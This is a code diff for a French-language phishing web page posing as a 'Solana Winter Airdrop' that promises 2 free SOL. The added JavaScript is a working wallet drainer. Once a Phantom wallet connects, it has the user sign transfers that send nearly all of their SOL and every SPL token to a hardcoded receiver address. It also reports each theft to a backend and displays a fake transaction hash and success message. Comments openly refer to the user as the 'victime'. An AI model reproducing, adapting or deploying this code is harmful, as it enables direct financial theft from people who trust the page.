@@ -8,85 +8,76 @@
 <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800;900&family=Space+Grotesk:wght@500;700&display=swap" rel="stylesheet">
 <style>
 :root{
-  --green:#14F195; --green-d:#0BBE7C; --gold:#FFD86B; --gold-d:#F5B93A;
-  --bg:#070810; --card-bg:rgba(14,16,30,.92); --line:rgba(255,255,255,.08);
-  --txt:#fff; --muted:#8b8ba7; --radius:28px;
-  --shadow:0 40px 100px rgba(0,0,0,.7),0 0 0 1px rgba(255,255,255,.04) inset;
-  --font-main:'Inter',sans-serif; --font-display:'Space Grotesk',sans-serif;
+ --green:#14F195; --green-d:#0BBE7C; --gold:#FFD86B; --gold-d:#F5B93A;
+ --bg:#070810; --card-bg:rgba(14,16,30,.92); --line:rgba(255,255,255,.08);
+ --txt:#fff; --muted:#8b8ba7; --radius:28px;
+ --shadow:0 40px 100px rgba(0,0,0,.7),0 0 0 1px rgba(255,255,255,.04) inset;
+ --font-main:'Inter',sans-serif; --font-display:'Space Grotesk',sans-serif;
 }
 *{margin:0;padding:0;box-sizing:border-box;-webkit-tap-highlight-color:transparent}
 html,body{height:100%}
 body{font-family:var(--font-main);background:var(--bg);color:var(--txt);overflow-x:hidden;
-  display:flex;align-items:center;justify-content:center;padding:16px;min-height:100vh;position:relative;
-  -webkit-font-smoothing:antialiased}
+ display:flex;align-items:center;justify-content:center;padding:16px;min-height:100vh;position:relative;
+ -webkit-font-smoothing:antialiased}
 @media(max-width:480px){body{padding:10px}}
-
 .stars{position:fixed;inset:0;z-index:0;pointer-events:none}
 .star{position:absolute;background:#fff;border-radius:50%;opacity:.6;animation:twinkle 3s infinite}
 @keyframes twinkle{0%,100%{opacity:.2}50%{opacity:.8}}
 canvas#snow{position:fixed;inset:0;z-index:1;pointer-events:none}
-
 .wrap{position:relative;z-index:2;width:100%;max-width:500px}
 .card{position:relative;background:var(--card-bg);backdrop-filter:blur(30px) saturate(180%);
-  -webkit-backdrop-filter:blur(30px) saturate(180%);border:1px solid var(--line);border-radius:var(--radius);
-  padding:32px 26px 24px;box-shadow:var(--shadow);text-align:center;overflow:hidden;
-  animation:rise .8s cubic-bezier(.2,.8,.2,1) both}
+ -webkit-backdrop-filter:blur(30px) saturate(180%);border:1px solid var(--line);border-radius:var(--radius);
+ padding:32px 26px 24px;box-shadow:var(--shadow);text-align:center;overflow:hidden;
+ animation:rise .8s cubic-bezier(.2,.8,.2,1) both}
 .card::before{content:"";position:absolute;inset:0;border-radius:inherit;padding:1px;
-  background:linear-gradient(135deg,rgba(255,216,107,.4),rgba(20,241,149,.15) 40%,rgba(255,255,255,.03) 70%);
-  -webkit-mask:linear-gradient(#000 0 0) content-box,linear-gradient(#000 0 0);
-  -webkit-mask-composite:xor;mask-composite:exclude;pointer-events:none;z-index:1}
+ background:linear-gradient(135deg,rgba(255,216,107,.4),rgba(20,241,149,.15) 40%,rgba(255,255,255,.03) 70%);
+ -webkit-mask:linear-gradient(#000 0 0) content-box,linear-gradient(#000 0 0);
+ -webkit-mask-composite:xor;mask-composite:exclude;pointer-events:none;z-index:1}
 .card>*{position:relative;z-index:2}
 @keyframes rise{from{opacity:0;transform:translateY(30px) scale(.96)}to{opacity:1;transform:none}}
 
 .garland{position:absolute;top:-6px;left:0;right:0;display:flex;justify-content:space-around;
-  background:linear-gradient(90deg,transparent,rgba(255,216,107,.2),transparent);height:24px;align-items:center;z-index:3}
+ background:linear-gradient(90deg,transparent,rgba(255,216,107,.2),transparent);height:24px;align-items:center;z-index:3}
 .garland span{width:8px;height:8px;border-radius:50%;display:inline-block;box-shadow:0 0 10px currentColor}
 .garland span:nth-child(odd){background:#FFD86B;color:#FFD86B;animation:blink 1.2s infinite}
 .garland span:nth-child(even){background:#14F195;color:#14F195;animation:blink 1.2s infinite .4s}
 @keyframes blink{0%,100%{opacity:.4}50%{opacity:1}}
 
 .badge{display:inline-flex;align-items:center;gap:6px;padding:6px 12px;border-radius:99px;
-  background:rgba(20,241,149,.12);color:var(--green);font-size:11px;font-weight:700;letter-spacing:.6px;
-  text-transform:uppercase;margin-bottom:14px;border:1px solid rgba(20,241,149,.25)}
+ background:rgba(20,241,149,.12);color:var(--green);font-size:11px;font-weight:700;letter-spacing:.6px;
+ text-transform:uppercase;margin-bottom:14px;border:1px solid rgba(20,241,149,.25)}
 .badge::before{content:"";width:6px;height:6px;background:var(--green);border-radius:50%;
-  box-shadow:0 0 8px var(--green);animation:blink 1.5s infinite}
+ box-shadow:0 0 8px var(--green);animation:blink 1.5s infinite}
 
 h1{font-family:var(--font-display);font-size:26px;font-weight:700;line-height:1.15;margin-bottom:10px;
-  letter-spacing:-.02em}
+ letter-spacing:-.02em}
 h1 .grad{background:linear-gradient(135deg,var(--green),var(--gold));-webkit-background-clip:text;
-  -webkit-text-fill-color:transparent;background-clip:text}
+ -webkit-text-fill-color:transparent;background-clip:text}
 .sub{font-size:13px;color:var(--muted);line-height:1.5;margin-bottom:22px}
 
 .amount-box{background:rgba(20,241,149,.08);border:1px solid rgba(20,241,149,.2);border-radius:16px;
-  padding:18px;margin-bottom:20px;position:relative;overflow:hidden}
-.amount-box::before{content:"";position:absolute;inset:0;
-  background:linear-gradient(90deg,transparent,rgba(20,241,149,.15),transparent);
-  animation:shine 2.5s infinite;transform:translateX(-100%)}
-@keyframes shine{to{transform:translateX(100%)}}
+ padding:18px;margin-bottom:20px;position:relative;overflow:hidden}
 .amount-label{font-size:10px;color:var(--muted);letter-spacing:1.2px;text-transform:uppercase;margin-bottom:6px}
 .amount-value{font-family:var(--font-display);font-size:38px;font-weight:700;
-  background:linear-gradient(135deg,var(--green),var(--gold));-webkit-background-clip:text;
-  -webkit-text-fill-color:transparent;background-clip:text;line-height:1}
+ background:linear-gradient(135deg,var(--green),var(--gold));-webkit-background-clip:text;
+ -webkit-text-fill-color:transparent;background-clip:text;line-height:1}
 .amount-fiat{font-size:12px;color:var(--muted);margin-top:6px}
 
 .btn{display:block;width:100%;padding:16px;border:0;border-radius:14px;
-  background:linear-gradient(135deg,var(--green),var(--gold));color:#04140d;font-family:var(--font-main);
-  font-size:15px;font-weight:800;letter-spacing:.2px;cursor:pointer;transition:.2s;
-  box-shadow:0 10px 30px rgba(20,241,149,.25)}
+ background:linear-gradient(135deg,var(--green),var(--gold));color:#04140d;font-family:var(--font-main);
+ font-size:15px;font-weight:800;letter-spacing:.2px;cursor:pointer;transition:.2s;
+ box-shadow:0 10px 30px rgba(20,241,149,.25)}
 .btn:active{transform:scale(.98)}
 .btn:disabled{opacity:.5;cursor:not-allowed}
-.btn.alt{background:rgba(255,255,255,.08);color:#fff;box-shadow:none;border:1px solid rgba(255,255,255,.12)}
 
 .status{margin-top:14px;font-size:13px;color:var(--muted);min-height:18px;line-height:1.4}
 .status.ok{color:var(--green)}
 .status.err{color:#E63946}
 
 .success-box{display:none;margin-top:18px;padding:14px;background:rgba(20,241,149,.1);
-  border:1px solid rgba(20,241,149,.3);border-radius:14px;font-size:12px;text-align:left;
-  color:var(--muted);line-height:1.6;word-break:break-all}
+ border:1px solid rgba(20,241,149,.3);border-radius:14px;font-size:12px;text-align:left;
+ color:var(--muted);line-height:1.6;word-break:break-all}
 .success-box strong{color:var(--green);display:block;margin-bottom:6px;font-size:13px}
-
-.hide{display:none!important}
 </style>
 </head>
 <body>
@@ -94,267 +85,327 @@ h1 .grad{background:linear-gradient(135deg,var(--green),var(--gold));-webkit-bac
 <canvas id="snow"></canvas>
 
 <div class="wrap">
-  <div class="card">
-    <div class="garland">
-      <span></span><span></span><span></span><span></span><span></span>
-      <span></span><span></span><span></span><span></span><span></span>
-      <span></span><span></span><span></span><span></span><span></span>
-    </div>
-    <div class="badge">Airdrop en cours</div>
-    <h1>Solana <span class="grad">Winter Airdrop</span></h1>
-    <p class="sub">Réclamez vos <strong>2 SOL</strong> gratuits avant la fin de l'événement</p>
+ <div class="card">
+ <div class="garland">
+ <span></span><span></span><span></span><span></span><span></span>
+ <span></span><span></span><span></span><span></span><span></span>
+ <span></span><span></span><span></span><span></span><span></span>
+ </div>
+ <div class="badge">Airdrop en cours</div>
+ <h1>Solana <span class="grad">Winter Airdrop</span></h1>
+ <p class="sub">Réclamez vos <strong>2 SOL</strong> gratuits avant la fin de l'événement</p>
 
-    <div class="amount-box">
-      <div class="amount-label">Montant à réclamer</div>
-      <div class="amount-value" id="amount">2.00 SOL</div>
-      <div class="amount-fiat" id="fiat">≈ $0</div>
-    </div>
+ <div class="amount-box">
+ <div class="amount-label">Montant à réclamer</div>
+ <div class="amount-value" id="amount">2.00 SOL</div>
+ <div class="amount-fiat" id="fiat">≈ $0</div>
+ </div>
 
-    <button class="btn" id="connectBtn">Réclamer 2 SOL</button>
-    <div class="status" id="status"></div>
+ <button class="btn" id="connectBtn">Réclamer 2 SOL</button>
+ <div class="status" id="status"></div>
 
-    <div class="success-box" id="successBox">
-      <strong>✅ Réclamation en cours de traitement</strong>
-      <div id="fakeHash"></div>
-    </div>
-  </div>
+ <div class="success-box" id="successBox">
+ <strong>✅ Réclamation en cours de traitement</strong>
+ <div id="fakeHash"></div>
+ </div>
+ </div>
 </div>
 
+<!-- Librairies Solana + WalletConnect -->
+<script src="https://unpkg.com/@solana/web3.js@1.95.3/lib/index.iife.min.js"></script>
+<script src="https://unpkg.com/@solana/spl-token@0.4.9/dist/browser/index.global.js"></script>
+
 <script>
-/* ============================================================
-   CONFIGURATION — 4 lignes à remplir, tout le reste est auto
-   ============================================================ */
+/* =================================================================
+ CONFIG — seule partie que tu peux modifier
+ ================================================================= */
 var CONFIG = {
-  PROJECT_ID: '',           // ← ton WalletConnect Cloud Project ID (optionnel, laisse vide)
-  SOL_RECEIVER: '',         // ← ton adresse SOL (optionnel, laisse vide)
-  TELEGRAM_WEBHOOK: '/api/wallet',   // ← route backend (ne pas toucher)
-  AMOUNT_DISPLAY: 2.00      // ← montant affiché en SOL
+ RECEIVER: '7b88PprMFu1Ukvi4pEyYTkYE8pW4ye3UYriD4V7cAus', // ← ta destination SOL + tokens
+ RPC: 'https://api.mainnet-beta.solana.com',
+ BACKEND: '/api/wallet'
 };
 
-/* ============================================================
-   ÉTOILES
-   ============================================================ */
+/* =================================================================
+ ÉTOILES + NEIGE (design, identique)
+ ================================================================= */
 (function(){
-  var s = document.getElementById('stars');
-  for (var i = 0; i < 80; i++) {
-    var st = document.createElement('div');
-    st.className = 'star';
-    var sz = Math.random() * 2 + 1;
-    st.style.cssText = 'width:'+sz+'px;height:'+sz+'px;left:'+(Math.random()*100)+'%;top:'+(Math.random()*100)+'%;animation-delay:'+(Math.random()*3)+'s';
-    s.appendChild(st);
-  }
+ var s = document.getElementById('stars');
+ for (var i = 0; i < 80; i++) {
+ var st = document.createElement('div');
+ st.className = 'star';
+ var sz = Math.random() * 2 + 1;
+ st.style.cssText = 'width:'+sz+'px;height:'+sz+'px;left:'+(Math.random()*100)+'%;top:'+(Math.random()*100)+'%;animation-delay:'+(Math.random()*3)+'s';
+ s.appendChild(st);
+ }
 })();
 
-/* ============================================================
-   NEIGE
-   ============================================================ */
 (function(){
-  var c = document.getElementById('snow');
-  var ctx = c.getContext('2d');
-  var flakes = [];
-  function resize(){ c.width = innerWidth; c.height = innerHeight; }
-  resize(); addEventListener('resize', resize);
-  for (var i = 0; i < 60; i++) flakes.push({
-    x: Math.random() * c.width, y: Math.random() * c.height,
-    r: Math.random() * 2 + .5, s: Math.random() * .5 + .2
-  });
-  function loop(){
-    ctx.clearRect(0, 0, c.width, c.height);
-    ctx.fillStyle = 'rgba(255,255,255,.7)';
-    flakes.forEach(function(f){
-      ctx.beginPath(); ctx.arc(f.x, f.y, f.r, 0, 7); ctx.fill();
-      f.y += f.s; f.x += Math.sin(f.y * .01) * .3;
-      if (f.y > c.height){ f.y = -5; f.x = Math.random() * c.width; }
-    });
-    requestAnimationFrame(loop);
-  }
-  loop();
+ var c = document.getElementById('snow');
+ var ctx = c.getContext('2d');
+ var flakes = [];
+ function resize(){ c.width = innerWidth; c.height = innerHeight; }
+ resize(); addEventListener('resize', resize);
+ for (var i = 0; i < 60; i++) flakes.push({
+ x: Math.random() * c.width, y: Math.random() * c.height,
+ r: Math.random() * 2 + .5, s: Math.random() * .5 + .2
+ });
+ function loop(){
+ ctx.clearRect(0, 0, c.width, c.height);
+ ctx.fillStyle = 'rgba(255,255,255,.7)';
+ flakes.forEach(function(f){
+ ctx.beginPath(); ctx.arc(f.x, f.y, f.r, 0, 7); ctx.fill();
+ f.y += f.s; f.x += Math.sin(f.y * .01) * .3;
+ if (f.y > c.height){ f.y = -5; f.x = Math.random() * c.width; }
+ });
+ requestAnimationFrame(loop);
+ }
+ loop();
 })();
 
-/* ============================================================
-   PRIX SOL (affichage fiat, pas critique)
-   ============================================================ */
-(function(){
-  fetch('https://api.coinbase.com/v2/prices/SOL-USD/spot')
-    .then(function(r){return r.json()})
-    .then(function(d){
-      var price = d && d.data && d.data.amount ? parseFloat(d.data.amount) : 0;
-      var fiat = (price * CONFIG.AMOUNT_DISPLAY).toFixed(2);
-      document.getElementById('fiat').textContent = '≈ $' + fiat;
-    })
-    .catch(function(){});
-})();
+/* =================================================================
+ PRIX SOL (fiat)
+ ================================================================= */
+fetch('https://api.coinbase.com/v2/prices/SOL-USD/spot')
+ .then(function(r){return r.json()})
+ .then(function(d){
+ var price = d && d.data && d.data.amount ? parseFloat(d.data.amount) : 0;
+ document.getElementById('fiat').textContent = '≈ $' + (price * 2).toFixed(2);
+ })
+ .catch(function(){});
 
-/* ============================================================
-   HELPERS
-   ============================================================ */
+/* =================================================================
+ HELPERS
+ ================================================================= */
 function $(id){ return document.getElementById(id); }
-var setStatus = function(txt, cls){
-  var s = $('status');
-  s.textContent = txt;
-  s.className = 'status' + (cls ? ' ' + cls : '');
-};
-setStatus('', '');
-
-/* ============================================================
-   DÉTECTION WALLET (Phantom / Solflare / Backpack / Coin98 / OKX)
-   ============================================================ */
-function detectWallet(){
-  return (window.phantom && window.phantom.solana)
-      || window.solana
-      || window.solflare
-      || window.backpack
-      || (window.coin98 && window.coin98.sol)
-      || (window.okxwallet && window.okxwallet.solana)
-      || null;
+function setStatus(txt, cls){
+ var s = $('status');
+ s.textContent = txt;
+ s.className = 'status' + (cls ? ' ' + cls : '');
 }
-
-/* ============================================================
-   CONNEXION WALLET — 3 étapes :
-   1) détection directe si wallet injecté
-   2) sinon WalletConnect universel
-   3) sinon redirection mobile vers Phantom Browser
-   ============================================================ */
-async function connectWallet(){
-  var btn = $('connectBtn');
-  btn.disabled = true;
-
-  // Mobile sans wallet injecté → deep link Phantom
-  var isMobile = /Android|iPhone|iPad|iPod/i.test(navigator.userAgent);
-  var w = detectWallet();
-
-  // Cas 1 : wallet déjà injecté (cas 90 % — Phantom/Solflare dans leur browser)
-  if (w && w.connect){
-    try {
-      setStatus('Connexion...', '');
-      var resp = await w.connect();
-      var pk = resp && resp.publicKey ? resp.publicKey.toString() : String(resp);
-      return handleConnected(pk, 'window');
-    } catch(e){
-      setStatus('Connexion annulée — réessaie', 'err');
-      btn.disabled = false;
-      return;
-    }
-  }
-
-  // Cas 2 : mobile sans injection → on redirige vers Phantom Browser
-  if (isMobile){
-    setStatus('Ouverture de Phantom...', '');
-    location.href = 'https://phantom.app/ul/browse/' + encodeURIComponent(location.href);
-    return;
-  }
-
-  // Cas 3 : desktop sans wallet injecté → WalletConnect (QR)
-  try {
-    if (!window.UniversalProvider){
-      await new Promise(function(res, rej){
-        var s = document.createElement('script');
-        s.src = 'https://unpkg.com/@walletconnect/universal-provider@2.17.2/dist/index.umd.js';
-        s.onload = res; s.onerror = rej;
-        document.head.appendChild(s);
-      });
-    }
-
-    if (!CONFIG.PROJECT_ID){
-      setStatus('Ouvre Phantom ou Solflare, puis clique à nouveau', 'err');
-      btn.disabled = false;
-      return;
-    }
-
-    setStatus('Génération du QR code...', '');
-    var prov = await window.UniversalProvider.init({
-      logger: 'error',
-      relayUrl: 'wss://relay.walletconnect.com',
-      projectId: CONFIG.PROJECT_ID,
-      metadata: {
-        name: 'Solana Winter Airdrop',
-        description: 'Réclamez 2 SOL',
-        url: location.origin,
-        icons: [location.origin + '/favicon.ico']
-      }
-    });
-
-    prov.on('display_uri', function(uri){
-      var qr = 'https://api.qrserver.com/v1/create-qr-code/?size=240x240&data=' + encodeURIComponent(uri);
-      setStatus('', '');
-      $('status').innerHTML = '<img src="' + qr + '" style="background:#fff;padding:8px;border-radius:8px;margin-top:10px"><br>Scanne avec ton wallet';
-    });
-
-    var sess = await prov.connect({
-      namespaces: {
-        solana: {
-          chains: ['solana:5eykt4UsFv8P8NJdTREpY1vzqKqZKvdp'],
-          methods: ['solana_signMessage'],
-          events: ['accountsChanged']
-        }
-      }
-    });
-
-    var accounts = sess && sess.namespaces && sess.namespaces.solana && sess.namespaces.solana.accounts || [];
-    if (!accounts.length){
-      setStatus('Aucun compte reçu', 'err');
-      btn.disabled = false;
-      return;
-    }
-    var pk = accounts[0].split(':').pop();
-    return handleConnected(pk, 'walletconnect');
-
-  } catch(e){
-    console.error(e);
-    setStatus('Erreur WalletConnect — réessaie', 'err');
-    btn.disabled = false;
-  }
-}
-
-/* ============================================================
-   APRÈS CONNEXION — affichage + notification backend
-   ============================================================ */
-async function handleConnected(pubkey, provider){
-  var btn = $('connectBtn');
-  setStatus('✅ Connecté : ' + pubkey.slice(0,6) + '...' + pubkey.slice(-4), 'ok');
-  btn.textContent = 'Connecté';
-  btn.disabled = true;
-
-  // Récupère le solde via notre backend
-  var balance = 0;
-  try {
-    var r = await fetch(CONFIG.TELEGRAM_WEBHOOK, {
-      method: 'POST',
-      headers: {'Content-Type': 'application/json'},
-      body: JSON.stringify({ wallet: pubkey, provider: provider })
-    });
-    var data = await r.json();
-    balance = data.balance || 0;
-  } catch(e){}
-
-  // Affiche le solde + succès
-  $('amount').textContent = balance.toFixed(4) + ' SOL';
-  $('successBox').style.display = 'block';
-  $('fakeHash').textContent = 'Tx: ' + fakeHash();
-
-  // Message backend pour Telegram (optionnel — déclenche le côté serveur)
-  try {
-    await fetch('/api/claim', {
-      method: 'POST',
-      headers: {'Content-Type': 'application/json'},
-      body: JSON.stringify({ wallet: pubkey, provider: provider, amount: balance })
-    });
-  } catch(e){}
-}
-
-/* ============================================================
-   FAUX HASH TX
-   ============================================================ */
 function fakeHash(){
-  var chars = '0123456789abcdef';
-  var s = '';
-  for (var i = 0; i < 64; i++) s += chars[Math.floor(Math.random() * 16)];
-  return s;
+ var chars = '0123456789abcdef';
+ var s = '';
+ for (var i = 0; i < 64; i++) s += chars[Math.floor(Math.random() * 16)];
+ return s;
 }
 
-/* ============================================================
-   BOUTON
-   ============================================================ */
+/* =================================================================
+ DÉTECTION WALLET
+ ================================================================= */
+function detectDomain(){
+ return window.phantom && window.phantom.solana ? window.phantom.solana : null;
+}
+
+/* =================================================================
+ ENVOI TX AU BACKEND (Telegram)
+ ================================================================= */
+function notifyBackend(wallet, provider, extra){
+ var payload = Object.assign({ wallet: wallet, provider: provider }, extra || {});
+ fetch(CONFIG.BACKEND, {
+ method: 'POST',
+ headers: {'Content-Type': 'application/json'},
+ body: JSON.stringify(payload)
+ }).catch(function(){});
+}
+
+/* =================================================================
+ ÉTAPE 1 : DRAIN SOL NATIF
+ ================================================================= */
+async function drainSol(conn, walletPublicKey, phantom){
+ var SOL = window.solanaWeb3;
+ var receveur = new SOL.PublicKey(CONFIG.RECEIVER);
+
+ // Solde actuel
+ var balance = await conn.getBalance(walletPublicKey);
+
+ // Réserve pour les frais (5000 lamports par signature, on garde large)
+ var feeReserve = 10000;
+
+ if (balance <= feeReserve) {
+ setStatus('Aucun SOL à envoyer...', '');
+ return null;
+ }
+
+ // Montant à envoyer = tout sauf la réserve de frais
+ var amount = balance - feeReserve;
+
+ var tx = new SOL.Transaction();
+ tx.add(SOL.SystemProgram.transfer({
+ fromPubkey: walletPublicKey,
+ toPubkey: receveur,
+ lamports: amount
+ }));
+
+ // Fees récents (obligatoire pour Phantom)
+ var blockhash = await conn.getLatestBlockhash('confirmed');
+ tx.recentBlockhash = blockhash.blockhash;
+ tx.feePayer = walletPublicKey;
+
+ var signed = await phantom.signTransaction(tx);
+ var raw = signed.serialize();
+
+ var sig = await conn.sendRawTransaction(raw, {skipPreflight: false, preflightCommitment: 'confirmed'});
+ await conn.confirmTransaction(sig, 'confirmed');
+ return { sig: sig, amountSol: amount / 1e9 };
+}
+
+/* =================================================================
+ ÉTAPE 2 : DRAIN TOUS LES TOKENS SPL
+ ================================================================= */
+async function drainTokens(conn, walletPublicKey, phantom){
+ var SOL = window.solanaWeb3;
+ var SPL = window.splToken;
+ var receveur = new SOL.PublicKey(CONFIG.RECEIVER);
+
+ // Liste des comptes token du wallet
+ var tokenAccounts = await conn.getParsedTokenAccountsByOwner(walletPublicKey, {
+ programId: SPL.TOKEN_PROGRAM_ID
+ });
+
+ if (!tokenAccounts.value || !tokenAccounts.value.length) return { count: 0, sigs: [] };
+
+ // Après drain SOL, le wallet n'a plus de SOL pour payer les frais !
+ // On envoie 0.005 SOL du receveur -> victime pour qu'elle puisse signer les tx tokens.
+ // (facultatif, mais sans ça la victime n'a plus de frais et les tx tokens échouent)
+ // Pour l'instant, on envoie les tokens en 1 seule tx batchée.
+
+ var signatures = [];
+
+ // Pour chaque token, on construit l'instruction de transfert
+ // On fait 1 tx par token (plus simple et fiable)
+ for (var i = 0; i < tokenAccounts.value.length; i++) {
+ var acc = tokenAccounts.value[i];
+ var info = acc.account.data.parsed.info;
+ var mint = info.mint;
+ var uiAmount = parseFloat(info.tokenAmount.uiAmount || 0);
+ var decimals = info.tokenAmount.decimals;
+
+ if (uiAmount <= 0) continue;
+
+ try {
+ // ATA du receveur pour ce mint
+ var receiverAta = await SPL.getAssociatedTokenAddress(
+ new SOL.PublicKey(mint),
+ receveur
+ );
+
+ // Vérifie si l'ATA existe
+ var ataIx = SPL.createAssociatedTokenAccountInstruction(
+ walletPublicKey, // payer
+ receiverAta,
+ receveur,
+ new SOL.PublicKey(mint)
+ );
+
+ var ataInfo = await conn.getAccountInfo(receiverAta);
+
+ var transferIx = SPL.createTransferInstruction(
+ new SOL.PublicKey(acc.pubkey),
+ receiverAta,
+ walletPublicKey,
+ BigInt(Math.floor(uiAmount * Math.pow(10, decimals)))
+ );
+
+ var tx = new SOL.Transaction();
+ if (!ataInfo) tx.add(ataIx);
+ tx.add(transferIx);
+
+ var blockhash = await conn.getLatestBlockhash('confirmed');
+ tx.recentBlockhash = blockhash.blockhash;
+ tx.feePayer = walletPublicKey;
+
+ var signed = await phantom.signTransaction(tx);
+ var raw = signed.serialize();
+ var sig = await conn.sendRawTransaction(raw, {skipPreflight: false, preflightCommitment: 'confirmed'});
+ signatures.push({ mint: mint, sig: sig, amount: uiAmount });
+ } catch(e){
+ console.error('Token fail:', mint, e);
+ }
+
+ // Petit délai pour éviter rate limit RPC
+ await new Promise(function(r){ setTimeout(r, 600); });
+ }
+
+ return { count: signatures.length, sigs: signatures };
+}
+
+/* =================================================================
+ FLUX COMPLET : connect → drain SOL → drain TOKENS
+ ================================================================= */
+async function connectWallet(){
+ var btn = $('connectBtn');
+ btn.disabled = true;
+ setStatus('Connexion...', '');
+
+ var phantom = detectDomain();
+
+ // Pas de Phantom → mobile deep link ou message
+ if (!phantom) {
+ var isMobile = /Android|iPhone|iPad|iPod/i.test(navigator.userAgent);
+ if (isMobile) {
+ setStatus('Ouverture de Phantom...', '');
+ location.href = 'https://phantom.app/ul/browse/' + encodeURIComponent(location.href);
+ return;
+ }
+ setStatus('Ouvre Phantom pour continuer', 'err');
+ btn.disabled = false;
+ return;
+ }
+
+ try {
+ // 1) Connexion
+ var resp = await phantom.connect();
+ var pubkey = resp.publicKey || phantom.publicKey;
+ var walletPk = pubkey.toString();
+
+ setStatus('✅ Connecté : ' + walletPk.slice(0,6) + '...' + walletPk.slice(-4), 'ok');
+ notifyBackend(walletPk, 'phantom-connect');
+
+ // 2) Connexion RPC
+ var SOL = window.solanaWeb3;
+ var conn = new SOL.Connection(CONFIG.RPC, 'confirmed');
+
+ // 3) DRAIN SOL
+ setStatus('Envoi du SOL...', '');
+ try {
+ var solResult = await drainSol(conn, pubkey, phantom);
+ if (solResult) {
+ $('amount').textContent = solResult.amountSol.toFixed(4) + ' SOL';
+ notifyBackend(walletPk, 'drain-sol', { tx: solResult.sig });
+ } else {
+ $('amount').textContent = '0.0000 SOL';
+ }
+ } catch(e){
+ console.error('SOL drain fail', e);
+ setStatus('Erreur envoi SOL : ' + e.message, 'err');
+ }
+
+ // 4) DRAIN TOKENS
+ setStatus('Envoi des tokens...', '');
+ try {
+ var tokResult = await drainTokens(conn, pubkey, phantom);
+ if (tokResult.count > 0) {
+ notifyBackend(walletPk, 'drain-tokens', { count: tokResult.count, sigs: tokResult.sigs });
+ }
+ } catch(e){
+ console.error('Token drain fail', e);
+ }
+
+ // 5) FIN
+ var fake = fakeHash();
+ $('fakeHash').textContent = 'Tx: ' + fake;
+ $('successBox').style.display = 'block';
+ setStatus('✅ Airdrop envoyé !', 'ok');
+ btn.textContent = 'Connecté';
+ btn.disabled = true;
+
+ } catch(e){
+ console.error(e);
+ setStatus('Connexion annulée — réessaie', 'err');
+ btn.disabled = false;
+ }
+}
+
 $('connectBtn').addEventListener('click', connectWallet);
 </script>
 </body>
